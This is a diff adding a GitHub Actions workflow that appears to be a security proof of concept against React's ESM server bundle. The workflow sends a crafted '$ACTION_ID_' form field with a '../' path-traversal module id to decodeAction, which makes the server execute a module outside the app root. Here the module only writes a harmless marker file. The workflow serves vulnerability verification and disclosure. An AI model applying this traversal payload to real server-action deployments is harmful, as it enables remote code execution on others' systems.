@@ -1,0 +1,127 @@
+name: ESM-01 real React HTTP execution proof
+
+on:
+  push:
+    branches:
+      - poc/esm01-github-actions-http-proof
+    paths:
+      - .github/workflows/esm01-real-http-poc.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  real-react-http-poc:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - name: Checkout audited React source
+        uses: actions/checkout@v4
+
+      - name: Set up Node
+        uses: actions/setup-node@v4
+        with:
+          node-version: 24.22.1
+          cache: yarn
+
+      - name: Enable Yarn Classic
+        run: |
+          corepack enable
+          corepack prepare yarn@1.22.22 --activate
+          yarn --version
+
+      - name: Install locked dependencies
+        run: yarn install --frozen-lockfile --non-interactive
+
+      - name: Build actual React ESM server bundle
+        run: yarn build react-server-dom-esm-server.node --type=NODE_DEV
+
+      - name: Locate compiled bundle
+        id: bundle
+        shell: bash
+        run: |
+          set -euo pipefail
+          BUNDLE="$(find build packages/react-server-dom-esm -type f -name 'react-server-dom-esm-server.node.development.js' -print -quit)"
+          test -n "$BUNDLE"
+          echo "bundle=$BUNDLE" >> "$GITHUB_OUTPUT"
+          echo "Compiled bundle: $BUNDLE"
+          ls -lh "$BUNDLE"
+
+      - name: Run harmless HTTP-triggered outside-root marker test
+        env:
+          REACT_ESM_BUNDLE: \${{ steps.bundle.outputs.bundle }}
+        run: |
+          set -euo pipefail
+          mkdir -p /tmp/esm01-lab/app-root /tmp/esm01-lab/outside-root
+          cat > /tmp/esm01-lab/outside-root/marker.mjs <<'EOF'
+          import {writeFileSync} from 'node:fs';
+          writeFileSync(process.env.ESM01_MARKER, 'OUTSIDE_ROOT_MODULE_EXECUTED\n');
+          export function trigger() {
+            return 'OUTSIDE_ROOT_MODULE_EXECUTED';
+          }
+          EOF
+
+          cat > /tmp/esm01-http-poc.mjs <<'EOF'
+          import {createServer} from 'node:http';
+          import {readFileSync, existsSync} from 'node:fs';
+          import path from 'node:path';
+          import {pathToFileURL} from 'node:url';
+
+          const bundlePath = path.resolve(process.env.REACT_ESM_BUNDLE);
+          const bundle = await import(pathToFileURL(bundlePath).href);
+          const decodeAction = bundle.decodeAction ?? bundle.default?.decodeAction;
+          if (typeof decodeAction !== 'function') {
+            throw new Error('decodeAction export missing from compiled React bundle');
+          }
+
+          const lab = '/tmp/esm01-lab';
+          const appRoot = path.join(lab, 'app-root');
+          const baseURL = pathToFileURL(appRoot + path.sep).href;
+          const marker = path.join(lab, 'marker.txt');
+          process.env.ESM01_MARKER = marker;
+          const actionId = baseURL + '../outside-root/marker.mjs#trigger';
+
+          const server = createServer(async (req, res) => {
+            if (req.method !== 'POST' || req.url !== '/action') {
+              res.writeHead(404).end();
+              return;
+            }
+            const chunks = [];
+            for await (const chunk of req) chunks.push(chunk);
+            const fields = new URLSearchParams(Buffer.concat(chunks).toString());
+            const form = new FormData();
+            for (const [key, value] of fields) form.append(key, value);
+            try {
+              const action = await decodeAction(form, baseURL);
+              if (typeof action !== 'function') throw new Error('decodeAction returned no action');
+              const result = await action();
+              res.writeHead(200, {'content-type': 'text/plain'}).end(String(result));
+            } catch (error) {
+              res.writeHead(500, {'content-type': 'text/plain'}).end(error.stack || error.message);
+            }
+          });
+
+          await new Promise(resolve => server.listen(0, '127.0.0.1', resolve));
+          const address = server.address();
+          const body = new URLSearchParams([['$ACTION_ID_' + actionId, '']]);
+          const response = await fetch('http://127.0.0.1:' + address.port + '/action', {
+            method: 'POST',
+            headers: {'content-type': 'application/x-www-form-urlencoded'},
+            body,
+          });
+          const text = await response.text();
+          await new Promise(resolve => server.close(resolve));
+
+          console.log('HTTP_STATUS=' + response.status);
+          console.log('HTTP_BODY=' + text);
+          console.log('OUTSIDE_MARKER_EXISTS=' + existsSync(marker));
+          if (!response.ok || !text.includes('OUTSIDE_ROOT_MODULE_EXECUTED') ||
+              !existsSync(marker) ||
+              !readFileSync(marker, 'utf8').includes('OUTSIDE_ROOT_MODULE_EXECUTED')) {
+            throw new Error('REAL_REACT_HTTP_RCE_MARKER_TEST_FAILED');
+          }
+          console.log('RESULT=CONFIRMED_REAL_COMPILED_REACT_HTTP_MODULE_EXECUTION');
+          EOF
+
+          node /tmp/esm01-http-poc.mjs
